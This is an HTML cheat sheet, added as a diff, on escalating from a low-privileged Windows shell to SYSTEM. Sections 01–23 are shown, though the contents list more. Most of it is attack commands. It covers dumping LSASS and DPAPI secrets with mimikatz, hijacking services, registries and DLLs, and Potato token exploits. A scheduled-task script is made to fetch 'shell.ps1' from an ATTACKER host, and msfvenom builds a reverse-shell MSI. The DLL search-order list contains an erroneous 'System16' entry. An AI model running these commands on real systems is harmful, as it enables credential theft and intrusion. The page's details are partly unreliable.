@@ -1,0 +1,431 @@
+<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>Windows Privilege Escalation -- Complete</title><style>
+:root{--bg:#0a0e14;--panel:#111722;--panel2:#141b26;--border:#22303f;--green:#9fef00;--green-dim:#5c7a17;--white:#e6edf3;--grey:#8b95a1;--red:#ff5c5c;--orange:#ffb454;--blue:#58a6ff;}
+*{box-sizing:border-box;}body{background:var(--bg);color:var(--white);margin:0;padding:0;font-family:'Segoe UI',Arial,sans-serif;line-height:1.65;}
+.page{max-width:960px;margin:0 auto;padding:40px 28px 80px;}
+h1,h2,h3{font-family:'Consolas','Menlo',monospace;color:var(--white);}
+code{font-family:'Consolas','Menlo',monospace;background:#1a2230;color:var(--green);padding:1px 5px;border-radius:3px;font-size:.91em;}
+.cover{text-align:center;padding:70px 20px 40px;border-bottom:2px solid var(--green);margin-bottom:10px;}
+.cover-badge{display:inline-block;color:var(--bg);background:var(--green);font-family:'Consolas',monospace;font-weight:bold;padding:6px 16px;border-radius:3px;letter-spacing:2px;font-size:13px;}
+.cover-title{font-size:30px;margin:22px 0 12px;}.cover-sub{color:var(--grey);font-size:14px;margin-bottom:26px;}
+.cover-meta div{border-left:3px solid var(--green-dim);padding:5px 13px;font-size:13.5px;max-width:680px;margin:10px auto;}
+.toc{padding:28px 0 8px;}.toc h2{color:var(--green);font-size:13px;letter-spacing:3px;text-transform:uppercase;border-bottom:1px solid var(--border);padding-bottom:9px;}
+.toc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:13px;}
+.toc-item{display:flex;align-items:center;gap:10px;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:9px 13px;text-decoration:none;color:var(--white);font-size:13px;}
+.toc-num{color:var(--green);font-family:'Consolas',monospace;font-weight:bold;font-size:11.5px;}
+.module{padding:32px 0;border-top:1px solid var(--border);}
+.module h2{font-size:19px;display:flex;align-items:center;gap:12px;margin-bottom:14px;}
+.tag{background:var(--green);color:var(--bg);font-size:12px;padding:3px 9px;border-radius:4px;font-weight:bold;}
+p{color:#c8d1dc;font-size:15px;}
+pre.code{background:#0d1117;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:6px;padding:11px 14px;overflow-x:auto;white-space:pre-wrap;word-wrap:break-word;margin:9px 0;}
+pre.code code{background:none;padding:0;color:var(--white);font-size:12.5px;}
+.code-label{color:var(--blue);font-size:10px;letter-spacing:1px;text-transform:uppercase;margin:11px 0 -4px 0;font-family:'Consolas',monospace;}
+.opts{width:100%;border-collapse:collapse;margin:9px 0 15px;font-size:13px;}
+.opts th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.opts td{padding:8px 9px;border-bottom:1px solid #1a2230;color:#c8d1dc;vertical-align:top;}
+.opts td.flag{font-family:'Consolas',monospace;color:var(--green);white-space:nowrap;font-weight:bold;}
+.cheat{width:100%;border-collapse:collapse;margin:12px 0;font-size:12px;}
+.cheat th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.cheat td{padding:6px 9px;border-bottom:1px solid #1a2230;vertical-align:top;color:#c8d1dc;}
+.callout{display:flex;gap:10px;background:var(--panel2);border-radius:6px;padding:10px 14px;margin:12px 0;font-size:13.5px;color:#c8d1dc;border-left:3px solid var(--grey);}
+.callout.tip{border-left-color:var(--green);} .callout.warn{border-left-color:var(--orange);} .callout.note{border-left-color:var(--blue);}
+.decision{background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:12px 15px;margin:10px 0;}
+.decision b{color:var(--green);font-family:'Consolas',monospace;font-size:13px;}
+.decision div{color:#c8d1dc;font-size:13.5px;margin-top:4px;}
+footer{text-align:center;padding:28px 20px;color:var(--grey);font-size:12px;border-top:1px solid var(--border);font-family:'Consolas',monospace;}
+@media print{body{background:#0a0e14!important;-webkit-print-color-adjust:exact;print-color-adjust:exact;}}
+@media (max-width:700px){.toc-grid{grid-template-columns:1fr;}}
+</style>
+<body><div class='page'><section class="cover">
+<div class="cover-badge">WINDOWS &middot; PRIVESC &middot; COMPLETE</div>
+<h1 class="cover-title">WINDOWS PRIVILEGE ESCALATION</h1>
+<p class="cover-sub">Enumeration &middot; Credentials &middot; Services &middot; Tokens &middot; Kernel &middot; AD Bridge &middot; Hardening</p>
+<div class="cover-meta">
+<div><span>Focus</span>Every major path from a low-privileged Windows shell to SYSTEM, categorized end to end</div>
+</div></section><section class="toc"><h2>Contents</h2><div class="toc-grid">
+<a class="toc-item" href="#s01"><span class="toc-num">01</span><span>Core Enumeration</span></a>
+<a class="toc-item" href="#s02"><span class="toc-num">02</span><span>Automated Enumeration Tools</span></a>
+<a class="toc-item" href="#s03"><span class="toc-num">03</span><span>Network &amp; Firewall Enumeration</span></a>
+<a class="toc-item" href="#s04"><span class="toc-num">04</span><span>Credential Hunting -- Files &amp; Configs</span></a>
+<a class="toc-item" href="#s05"><span class="toc-num">05</span><span>Credential Hunting -- Registry</span></a>
+<a class="toc-item" href="#s06"><span class="toc-num">06</span><span>Group Policy Preferences (GPP cpassword)</span></a>
+<a class="toc-item" href="#s07"><span class="toc-num">07</span><span>Credential Hunting -- Memory &amp; LSASS</span></a>
+<a class="toc-item" href="#s08"><span class="toc-num">08</span><span>DPAPI Secrets</span></a>
+<a class="toc-item" href="#s09"><span class="toc-num">09</span><span>Browser &amp; Application Saved Credentials</span></a>
+<a class="toc-item" href="#s10"><span class="toc-num">10</span><span>Saved Sessions / Credential Manager / RDP</span></a>
+<a class="toc-item" href="#s11"><span class="toc-num">11</span><span>Unquoted Service Path</span></a>
+<a class="toc-item" href="#s12"><span class="toc-num">12</span><span>Weak Service Permissions</span></a>
+<a class="toc-item" href="#s13"><span class="toc-num">13</span><span>Weak Service Binary / Folder Permissions</span></a>
+<a class="toc-item" href="#s14"><span class="toc-num">14</span><span>Weak Registry Permissions for Services</span></a>
+<a class="toc-item" href="#s15"><span class="toc-num">15</span><span>DLL Hijacking (Search Order)</span></a>
+<a class="toc-item" href="#s16"><span class="toc-num">16</span><span>DLL Search Order / PATH Abuse (Non-Service Processes)</span></a>
+<a class="toc-item" href="#s17"><span class="toc-num">17</span><span>COM Hijacking</span></a>
+<a class="toc-item" href="#s18"><span class="toc-num">18</span><span>Scheduled Tasks</span></a>
+<a class="toc-item" href="#s19"><span class="toc-num">19</span><span>Startup Folder &amp; Run/RunOnce Registry Keys</span></a>
+<a class="toc-item" href="#s20"><span class="toc-num">20</span><span>WMI Event Subscriptions</span></a>
+<a class="toc-item" href="#s21"><span class="toc-num">21</span><span>AlwaysInstallElevated</span></a>
+<a class="toc-item" href="#s22"><span class="toc-num">22</span><span>Local Group Policy / Logon Script Abuse</span></a>
+<a class="toc-item" href="#s23"><span class="toc-num">23</span><span>Token Impersonation -- the Potato Family</span></a>
+<a class="toc-item" href="#s24"><span class="toc-num">24</span><span>SeBackupPrivilege / SeRestorePrivilege</span></a>
+<a class="toc-item" href="#s25"><span class="toc-num">25</span><span>SeTakeOwnershipPrivilege</span></a>
+<a class="toc-item" href="#s26"><span class="toc-num">26</span><span>SeDebugPrivilege</span></a>
+<a class="toc-item" href="#s27"><span class="toc-num">27</span><span>SeLoadDriverPrivilege</span></a>
+<a class="toc-item" href="#s28"><span class="toc-num">28</span><span>Lesser-Known Privileges</span></a>
+<a class="toc-item" href="#s29"><span class="toc-num">29</span><span>UAC Bypass</span></a>
+<a class="toc-item" href="#s30"><span class="toc-num">30</span><span>Privileged Local &amp; Domain Groups</span></a>
+<a class="toc-item" href="#s31"><span class="toc-num">31</span><span>LOLBAS -- Living Off The Land Binaries</span></a>
+<a class="toc-item" href="#s32"><span class="toc-num">32</span><span>Kernel &amp; OS Exploits</span></a>
+<a class="toc-item" href="#s33"><span class="toc-num">33</span><span>Print Spooler Specific Bugs</span></a>
+<a class="toc-item" href="#s34"><span class="toc-num">34</span><span>NTFS Junctions &amp; Symlink Abuse</span></a>
+<a class="toc-item" href="#s35"><span class="toc-num">35</span><span>Writable PATH / Autorun Software Install Abuse</span></a>
+<a class="toc-item" href="#s36"><span class="toc-num">36</span><span>Named Pipes</span></a>
+<a class="toc-item" href="#s37"><span class="toc-num">37</span><span>Active Directory Bridge Techniques</span></a>
+<a class="toc-item" href="#s38"><span class="toc-num">38</span><span>WSL / Containers / Virtualization</span></a>
+<a class="toc-item" href="#s39"><span class="toc-num">39</span><span>Windows Hardening</span></a>
+<a class="toc-item" href="#s40"><span class="toc-num">40</span><span>Master Cheat Sheet</span></a>
+<a class="toc-item" href="#decision"><span class="toc-num">&#9679;</span><span>Decision Guide</span></a>
+
+</div></section>
+<section class="module" id="s01"><h2><span class="tag">01</span> Core Enumeration</h2>
+<p>Always orient yourself first: whoami /all, systeminfo, whoami /priv. Everything else branches from what these three show you.</p>
+<table class='cheat'><thead><tr><th>Check</th><th>Command</th></tr></thead><tbody><tr><td class="flag">User / groups / privileges</td><td>whoami /all, whoami /priv, whoami /groups</td></tr><tr><td class="flag">OS / build / patch level</td><td>systeminfo, wmic qfe get Caption,HotFixID,InstalledOn</td></tr><tr><td class="flag">Local users</td><td>net user, net user &lt;name&gt;</td></tr><tr><td class="flag">Local admins</td><td>net localgroup administrators</td></tr><tr><td class="flag">All local groups</td><td>net localgroup</td></tr><tr><td class="flag">Other logged-on sessions</td><td>query user, qwinsta</td></tr><tr><td class="flag">Processes</td><td>tasklist /v, Get-Process | Select ProcessName,Id,Path</td></tr><tr><td class="flag">Process-to-service map</td><td>tasklist /svc</td></tr><tr><td class="flag">Installed software</td><td>wmic product get name,version  (slow) or reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall /s</td></tr><tr><td class="flag">Drivers</td><td>driverquery -- cross-check versions for known vulnerable drivers</td></tr><tr><td class="flag">Services + binaries</td><td>wmic service get name,displayname,pathname,startmode</td></tr><tr><td class="flag">Scheduled tasks</td><td>schtasks /query /fo LIST /v</td></tr><tr><td class="flag">Environment variables</td><td>set, Get-ChildItem Env:</td></tr><tr><td class="flag">PowerShell version / policy</td><td>$PSVersionTable, Get-ExecutionPolicy -List</td></tr><tr><td class="flag">.NET versions installed</td><td>reg query "HKLM\SOFTWARE\Microsoft\NET Framework Setup\NDP" /s</td></tr><tr><td class="flag">AV / EDR presence</td><td>Get-MpComputerStatus, wmic /namespace:\\root\SecurityCenter2 path AntiVirusProduct get displayName</td></tr><tr><td class="flag">WSL presence</td><td>wsl --list --verbose, wsl.exe whoami (if present, separate Linux filesystem/privesc surface)</td></tr></tbody></table>
+<div class="callout tip">&#10022;<div>Run winPEAS/Seatbelt/PowerUp for coverage in a real engagement, but build your own manual methodology too -- tools fail, get flagged by EDR, or can't be uploaded.</div></div>
+</section>
+<section class="module" id="s02"><h2><span class="tag">02</span> Automated Enumeration Tools</h2>
+<p>Each tool has a different detection footprint and focus -- use more than one when you can.</p>
+<table class='cheat'><thead><tr><th>Tool</th><th>Focus</th><th>Run</th></tr></thead><tbody><tr><td class="flag">winPEAS</td><td>Broad Windows enum, color-coded likely wins</td><td>.\winPEASx64.exe</td></tr><tr><td class="flag">Seatbelt</td><td>.NET, broad host/user survey, OPSEC-safe checks</td><td>.\Seatbelt.exe -group=all</td></tr><tr><td class="flag">PowerUp</td><td>Service/registry/file misconfig + one-shot abuse functions</td><td>Import-Module .\PowerUp.ps1; Invoke-AllChecks</td></tr><tr><td class="flag">Sherlock / Watson</td><td>Missing-patch -&gt; known local exploit matching</td><td>.\Watson.exe</td></tr><tr><td class="flag">SharpUp</td><td>C# port of key PowerUp checks, lighter footprint</td><td>.\SharpUp.exe audit</td></tr><tr><td class="flag">JAWS</td><td>PowerShell enum script, lightweight alternative to winPEAS</td><td>.\jaws-enum.ps1</td></tr><tr><td class="flag">LaZagne</td><td>Credential harvesting across dozens of apps/browsers</td><td>.\lazagne.exe all</td></tr><tr><td class="flag">PrivescCheck</td><td>PowerShell, modular checks with -Extended mode</td><td>Invoke-PrivescCheck -Extended</td></tr></tbody></table>
+</section>
+<section class="module" id="s03"><h2><span class="tag">03</span> Network &amp; Firewall Enumeration</h2>
+<pre class="code"><code>ipconfig /all
+arp -a
+route print
+netstat -ano
+net view
+net share
+net use
+netsh advfirewall show allprofiles
+netsh firewall show state</code></pre>
+<p>Local ports only reachable from the box (127.0.0.1) often host internal services (DBs, agents, web admin panels) worth tunneling to with chisel/plink once you have a foothold.</p>
+</section>
+<section class="module" id="s04"><h2><span class="tag">04</span> Credential Hunting -- Files &amp; Configs</h2>
+<div class="code-label">Unattended install leftovers (plaintext creds)</div>
+<pre class="code"><code>dir /s /b C:\Unattend.xml C:\Windows\Panther\Unattend.xml C:\Windows\Panther\Unattend\Unattend.xml 2&gt;nul
+type C:\Windows\Panther\Unattend.xml
+dir /s /b C:\Windows\system32\sysprep.inf C:\Windows\system32\sysprep\sysprep.xml 2&gt;nul</code></pre>
+<div class="code-label">IIS web.config connection strings</div>
+<pre class="code"><code>findstr /si password C:\inetpub\wwwroot\web.config
+Iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/.../Get-WebConfig.ps1')</code></pre>
+<div class="code-label">Generic config / backup / history sweep</div>
+<pre class="code"><code>dir /s /b *.config *.xml *.ini *.txt *.bak *.log 2&gt;nul
+findstr /spin "password" *.*
+type $Env:USERPROFILE\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></pre>
+<div class="code-label">McAfee SiteList.xml (reversible-encoded creds in older deployments)</div>
+<pre class="code"><code>dir /s /b SiteList.xml 2&gt;nul   # decode with McAfeeSitelistDecryptor or CrackMapExec's module</code></pre>
+<div class="code-label">Cloud / app credential files</div>
+<pre class="code"><code>dir /s /b %USERPROFILE%\.aws\credentials %USERPROFILE%\.azure %APPDATA%\gcloud 2&gt;nul
+dir /s /b *.kdbx *.ovpn *.rdp *.ppk 2&gt;nul    # KeePass / VPN / RDP / PuTTY private keys</code></pre>
+<div class="callout tip">&#10022;<div>Password reuse is common -- try every credential you find against every local user, RDP, WinRM, and any exposed internal service.</div></div>
+</section>
+<section class="module" id="s05"><h2><span class="tag">05</span> Credential Hunting -- Registry</h2>
+<div class="code-label">Autologon credentials</div>
+<pre class="code"><code>reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+# look for DefaultUserName / DefaultPassword / AltDefaultPassword</code></pre>
+<div class="code-label">PuTTY saved sessions (proxy creds, host keys -- rarely plaintext but worth checking)</div>
+<pre class="code"><code>reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s</code></pre>
+<div class="code-label">VNC server password (reversibly XOR-obfuscated, well-known key)</div>
+<pre class="code"><code>reg query "HKCU\Software\ORL\WinVNC3\Password"
+reg query "HKLM\SOFTWARE\RealVNC\WinVNC4" /v Password</code></pre>
+<div class="code-label">SNMP community strings</div>
+<pre class="code"><code>reg query "HKLM\SYSTEM\CurrentControlSet\Services\SNMP" /s</code></pre>
+<div class="code-label">Putty/WinSCP saved sessions and generic registry password sweep</div>
+<pre class="code"><code>reg query HKLM /f password /t REG_SZ /s
+reg query HKCU /f password /t REG_SZ /s</code></pre>
+</section>
+<section class="module" id="s06"><h2><span class="tag">06</span> Group Policy Preferences (GPP cpassword)</h2>
+<p>Legacy GPP let admins push local accounts, drive mappings, scheduled tasks and services with embedded credentials, AES-encrypted with a key Microsoft published (MS14-025). Any domain user can usually read SYSVOL.</p>
+<pre class="code"><code>dir /s /b \\&lt;DC&gt;\SYSVOL\*cpassword*
+findstr /S /I cpassword \\&lt;DC&gt;\SYSVOL\&lt;domain&gt;\Policies\*.xml</code></pre>
+<div class="code-label">Decrypt with the well-known static AES key</div>
+<pre class="code"><code>gpp-decrypt &lt;cpassword-blob&gt;
+# or: Get-GPPPassword.ps1 / crackmapexec smb &lt;target&gt; -M gpp_password</code></pre>
+</section>
+<section class="module" id="s07"><h2><span class="tag">07</span> Credential Hunting -- Memory &amp; LSASS</h2>
+<p>LSASS holds logon secrets for every session on the box. Dumping it needs SeDebugPrivilege (default for local admins) or an equivalent token trick.</p>
+<div class="code-label">Classic dump with procdump (Sysinternals, usually off AV radar as a signed MS binary)</div>
+<pre class="code"><code>procdump64.exe -accepteula -ma lsass.exe lsass.dmp</code></pre>
+<div class="code-label">Task Manager GUI method</div>
+<pre class="code"><code>Task Manager -&gt; Details -&gt; lsass.exe -&gt; right-click -&gt; Create dump file</code></pre>
+<div class="code-label">Fileless dump via comsvcs.dll MiniDump export (no extra binary dropped)</div>
+<pre class="code"><code>tasklist /FI "IMAGENAME eq lsass.exe"          ; note the PID
+rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump &lt;PID&gt; C:\temp\lsass.dmp full</code></pre>
+<div class="code-label">Offline parsing of the dump</div>
+<pre class="code"><code>mimikatz # sekurlsa::minidump lsass.dmp
+mimikatz # sekurlsa::logonpasswords
+# or: pypykatz lsa minidump lsass.dmp</code></pre>
+<div class="code-label">Live extraction (on-box, needs admin/debug)</div>
+<pre class="code"><code>mimikatz # privilege::debug
+mimikatz # sekurlsa::logonpasswords
+mimikatz # lsadump::sam
+mimikatz # lsadump::secrets</code></pre>
+</section>
+<section class="module" id="s08"><h2><span class="tag">08</span> DPAPI Secrets</h2>
+<p>DPAPI protects saved browser passwords, Wi-Fi keys, RDP credentials and Credential Manager vault entries, encrypted with a key derived from the user's or the machine's master key.</p>
+<div class="code-label">User master keys and blobs</div>
+<pre class="code"><code>dir /s /b %APPDATA%\Microsoft\Protect\&lt;SID&gt;\* 2&gt;nul
+dir /s /b %APPDATA%\Microsoft\Credentials\* %LOCALAPPDATA%\Microsoft\Credentials\* 2&gt;nul</code></pre>
+<div class="code-label">Decrypt with the user's logon password or an extracted masterkey</div>
+<pre class="code"><code>mimikatz # dpapi::masterkey /in:&lt;blob&gt; /sid:&lt;SID&gt; /password:&lt;pw&gt;
+mimikatz # dpapi::cred /in:&lt;credfile&gt; /masterkey:&lt;key&gt;
+# SharpDPAPI machinetriage / SharpDPAPI credentials  -- automates discovery+decrypt</code></pre>
+<div class="code-label">Machine-wide DPAPI (needs SYSTEM, decrypts for all local users via the DPAPI_SYSTEM LSA secret)</div>
+<pre class="code"><code>mimikatz # lsadump::secrets          # dumps DPAPI_SYSTEM among other LSA secrets
+mimikatz # dpapi::masterkey /in:&lt;blob&gt; /system</code></pre>
+</section>
+<section class="module" id="s09"><h2><span class="tag">09</span> Browser &amp; Application Saved Credentials</h2>
+<table class='opts'><thead><tr><th>Target</th><th>Location / Tool</th></tr></thead><tbody><tr><td class="flag">Chrome/Edge saved logins</td><td>%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data (SQLite, DPAPI-encrypted values)</td></tr><tr><td class="flag">Firefox saved logins</td><td>%APPDATA%\Mozilla\Firefox\Profiles\*\logins.json + key4.db</td></tr><tr><td class="flag">WiFi profiles</td><td>netsh wlan show profile name="SSID" key=clear</td></tr><tr><td class="flag">FileZilla saved sites</td><td>%APPDATA%\FileZilla\sitemanager.xml (plaintext)</td></tr><tr><td class="flag">OpenVPN / Generic apps</td><td>LaZagne.exe all -- automates 30+ apps/browsers in one pass</td></tr><tr><td class="flag">KeePass</td><td>Look for .kdbx + hints; KeeFarce/KeeThief can pull an unlocked DB's secrets from memory</td></tr></tbody></table>
+</section>
+<section class="module" id="s10"><h2><span class="tag">10</span> Saved Sessions / Credential Manager / RDP</h2>
+<pre class="code"><code>cmdkey /list                                                   # saved RDP/network creds
+runas /savecred /user:admin cmd.exe                           # reuse a saved cred set
+vaultcmd /list
+vaultcmd /listcreds:"Windows Credentials"
+vaultcmd /listcreds:"Web Credentials"</code></pre>
+<p>cmdkey entries plus runas /savecred let you execute as another saved user without ever seeing their plaintext password.</p>
+</section>
+<section class="module" id="s11"><h2><span class="tag">11</span> Unquoted Service Path</h2>
+<p>If a service's binary path has spaces and no quotes, Windows tries each space-delimited path segment in order as an executable.</p>
+<pre class="code"><code>wmic service get name,displayname,pathname,startmode | findstr /i /v "C:\Windows\\" | findstr /i /v """</code></pre>
+<div class="code-label">Lookup order for an unquoted path</div>
+<pre class="code"><code>C:\Program Files\Some App\Sub Folder\service.exe
+  1) C:\Program.exe
+  2) C:\Program Files\Some.exe
+  3) C:\Program Files\Some App\Sub.exe</code></pre>
+<pre class="code"><code>icacls "C:\Program Files\Some App"          # confirm write access to a leading segment
+copy payload.exe "C:\Program Files\Some.exe"
+sc stop VulnSvc &amp; sc start VulnSvc          # or wait for reboot / restart trigger</code></pre>
+<div class="callout warn">&#9888;<div>This is exactly why service binary paths with spaces should always be quoted -- an unquoted path trusts whatever the OS resolves first.</div></div>
+</section>
+<section class="module" id="s12"><h2><span class="tag">12</span> Weak Service Permissions</h2>
+<p>If your user/group can reconfigure a service's binary path, account, or start type, you can point it at a payload and restart it with its privileges.</p>
+<pre class="code"><code>accesschk.exe /accepteula -uwcqv "Authenticated Users" *     # services users can reconfigure
+accesschk.exe /accepteula -uwcqv "Everyone" *
+sc qc VulnSvc                                                 # view current binpath/start type/account
+sc config VulnSvc binpath= "C:\payload.exe"
+sc config VulnSvc obj= LocalSystem
+sc stop VulnSvc &amp; sc start VulnSvc</code></pre>
+<div class="code-label">PowerUp equivalent</div>
+<pre class="code"><code>Get-ServiceDetail -Name 'VulnSvc'
+Get-ModifiableServiceFile
+Get-ModifiableService
+Invoke-ServiceAbuse -Name 'VulnSvc' -Command "net localgroup administrators user /add"</code></pre>
+</section>
+<section class="module" id="s13"><h2><span class="tag">13</span> Weak Service Binary / Folder Permissions</h2>
+<p>If the service's executable or its containing folder is writable, replace the binary directly or plant a hijackable dependency alongside it.</p>
+<pre class="code"><code>icacls "C:\Program Files\VulnApp\service.exe"                 # look for (F)/(M) for Everyone/Users
+copy /y malicious.exe "C:\Program Files\VulnApp\service.exe"
+sc stop VulnSvc &amp; sc start VulnSvc</code></pre>
+</section>
+<section class="module" id="s14"><h2><span class="tag">14</span> Weak Registry Permissions for Services</h2>
+<p>Every service has a registry key under HKLM\SYSTEM\CurrentControlSet\Services\&lt;name&gt;. If that key (not just the binary) is writable, you can repoint ImagePath without touching the filesystem at all.</p>
+<pre class="code"><code>accesschk.exe /accepteula -kvuqsw hklm\system\currentcontrolset\services
+reg query HKLM\SYSTEM\CurrentControlSet\Services\VulnSvc
+reg add HKLM\SYSTEM\CurrentControlSet\Services\VulnSvc /v ImagePath /t REG_EXPAND_SZ /d "C:\payload.exe" /f
+sc stop VulnSvc &amp; sc start VulnSvc</code></pre>
+</section>
+<section class="module" id="s15"><h2><span class="tag">15</span> DLL Hijacking (Search Order)</h2>
+<p>A privileged process that loads a DLL from a writable, earlier-searched directory -- or requests one that doesn't exist at all -- will load an attacker-supplied DLL instead.</p>
+<pre class="code"><code>procmon64.exe                                                 # filter: Result == NAME NOT FOUND, Path ends in .dll
+icacls "C:\Program Files\VulnApp"                             # confirm write access to the app dir</code></pre>
+<div class="code-label">Default Windows DLL search order (when SafeDllSearchMode is on, the default)</div>
+<pre class="code"><code>1) The directory the executable was loaded from
+2) C:\Windows\System32
+3) C:\Windows\System16
+4) C:\Windows
+5) The current working directory
+6) Directories in the PATH environment variable</code></pre>
+<div class="code-label">Minimal payload DLL exporting the expected entry point</div>
+<pre class="code"><code>DllMain(...) { if (reason==DLL_PROCESS_ATTACH) system("net localgroup administrators user /add"); }</code></pre>
+<pre class="code"><code>copy evil.dll "C:\Program Files\VulnApp\missing.dll"
+# restart the service/process or wait for its scheduled trigger</code></pre>
+</section>
+<section class="module" id="s16"><h2><span class="tag">16</span> DLL Search Order / PATH Abuse (Non-Service Processes)</h2>
+<p>If the current working directory or a writable PATH entry is searched before the legitimate DLL/EXE location, a privileged scheduled task or shortcut that doesn't use an absolute path can be shadowed the same way as Linux's PATH abuse.</p>
+<pre class="code"><code>echo %PATH%
+icacls "C:\SomeWritableDirEarlyInPath"
+copy payload.exe "C:\SomeWritableDirEarlyInPath\legit.exe"</code></pre>
+</section>
+<section class="module" id="s17"><h2><span class="tag">17</span> COM Hijacking</h2>
+<p>If a COM class's registered InprocServer32 DLL is missing, or the registry key itself is writable by a low-privileged user, you can register your own DLL under that CLSID. When a privileged process later instantiates that COM object, your code runs with its privileges.</p>
+<pre class="code"><code>reg query "HKCU\Software\Classes\CLSID" /s | findstr /i inprocserver32
+# PowerUp / Sharp-SurfingAttackSurface style tools catalog auto-elevating / scheduled-task COM objects
+reg add "HKCU\Software\Classes\CLSID\{target-clsid}\InprocServer32" /ve /d "C:\payload.dll" /f</code></pre>
+<div class="callout note">&#8505;<div>The BITS, ICMLuaUtil, and IShellWindows COM objects underpin several Potato-family exploits -- see section 23.</div></div>
+</section>
+<section class="module" id="s18"><h2><span class="tag">18</span> Scheduled Tasks</h2>
+<p>A scheduled task running as SYSTEM (or another privileged account) that executes a world-writable script or binary is a direct path to its privileges.</p>
+<pre class="code"><code>schtasks /query /fo LIST /v | findstr /i "TaskName Run_As_User"
+icacls "C:\Scripts\backup.ps1"                                # writable script run by a privileged task
+echo "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER/shell.ps1')" &gt;&gt; C:\Scripts\backup.ps1
+schtasks /run /tn "VulnTask"                                  # trigger it, or wait for its schedule</code></pre>
+</section>
+<section class="module" id="s19"><h2><span class="tag">19</span> Startup Folder &amp; Run/RunOnce Registry Keys</h2>
+<p>Anything dropped in an all-users Startup folder, or written to a machine-wide Run key, executes for every user who logs on -- including admins.</p>
+<pre class="code"><code>dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"
+icacls "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"
+reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"
+reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v Updater /t REG_SZ /d "C:\payload.exe" /f</code></pre>
+</section>
+<section class="module" id="s20"><h2><span class="tag">20</span> WMI Event Subscriptions</h2>
+<p>WMI permanent event subscriptions (filter + consumer + binding) can run a command whenever a trigger fires (e.g. process start, logon). If you can write one, it persists and runs in whatever context the WMI provider host uses.</p>
+<pre class="code"><code>Get-WmiObject -Namespace root\subscription -Class __EventFilter
+Get-WmiObject -Namespace root\subscription -Class CommandLineEventConsumer
+# commonly scripted via Register-WmiEvent or a PowerSploit Persistence module</code></pre>
+</section>
+<section class="module" id="s21"><h2><span class="tag">21</span> AlwaysInstallElevated</h2>
+<p>When this policy is enabled in both HKLM and HKCU, any Windows Installer (.msi) package runs with SYSTEM rights regardless of the caller's privileges.</p>
+<pre class="code"><code>reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code></pre>
+<div class="code-label">Both must be 0x1 -- build and run a malicious MSI</div>
+<pre class="code"><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=443 -f msi -o evil.msi
+msiexec /quiet /qn /i evil.msi</code></pre>
+</section>
+<section class="module" id="s22"><h2><span class="tag">22</span> Local Group Policy / Logon Script Abuse</h2>
+<p>Logon/logoff/startup/shutdown scripts configured via gpedit (or pulled from a writable SYSVOL in a domain context) run with the logging-on user's or the machine's privileges.</p>
+<pre class="code"><code>gpedit.msc  -&gt; Computer Configuration -&gt; Windows Settings -&gt; Scripts
+reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Group Policy\Scripts" /s</code></pre>
+</section>
+<section class="module" id="s23"><h2><span class="tag">23</span> Token Impersonation -- the Potato Family</h2>
+<p>Common on service accounts (IIS AppPool, MSSQL, scheduled-task service accounts) holding SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege. Each variant abuses a different local NTLM relay / COM trigger to coerce a SYSTEM authentication, then impersonates the resulting token.</p>
+<pre class="code"><code>whoami /priv | findstr /i "SeImpersonate SeAssignPrimaryToken"</code></pre>
+<table class='cheat'><thead><tr><th>Tool</th><th>Technique / Notes</th></tr></thead><tbody><tr><td class="flag">RottenPotato</td><td>Original 2016 technique -- local NTLM relay via a fake OXID resolver; patched on modern builds</td></tr><tr><td class="flag">RottenPotatoNG</td><td>Rewritten RottenPotato, more reliable COM trigger, still patched on current builds</td></tr><tr><td class="flag">JuicyPotato</td><td>CLSID-driven DCOM abuse; needs a CLSID valid for the exact build -- largely patched post-2020 updates</td></tr><tr><td class="flag">JuicyPotatoNG</td><td>Modern CLSID-aware fork that re-covers builds JuicyPotato lost -- JuicyPotatoNG.exe -t * -p cmd.exe -a "" -l 1337</td></tr><tr><td class="flag">RoguePotato</td><td>Fakes an OXID resolver over a redirected port; needs an attacker-controlled redirector -- RoguePotato.exe -r ATTACKER -e "cmd /c whoami" -l 9999</td></tr><tr><td class="flag">PrintSpoofer</td><td>Abuses the Print Spooler's named pipe instead of DCOM -- most reliable on modern builds -- PrintSpoofer.exe -i -c cmd</td></tr><tr><td class="flag">EfsPotato / SharpEfsPotato</td><td>Abuses MS-EFSR RPC pipes instead of the spooler, useful when spooler is disabled</td></tr><tr><td class="flag">GodPotato</td><td>Covers Windows 8 through Server 2022 via a generalized RPC/COM trick -- GodPotato.exe -cmd "cmd /c whoami"</td></tr><tr><td class="flag">DCOMPotato</td><td>Targets a pair of specific, less-common DCOM services (PrintNotify / IManagedObject)</td></tr><tr><td class="flag">SweetPotato / CandyPotato</td><td>All-in-one loaders bundling multiple Potato techniques, auto-select by build</td></tr></tbody></table>
+<div class="callout note">&#8505;<div>If one variant fails (patched service, disabled spooler), try the next -- they overlap in coverage but none works on every build.</div></div>
+</section>
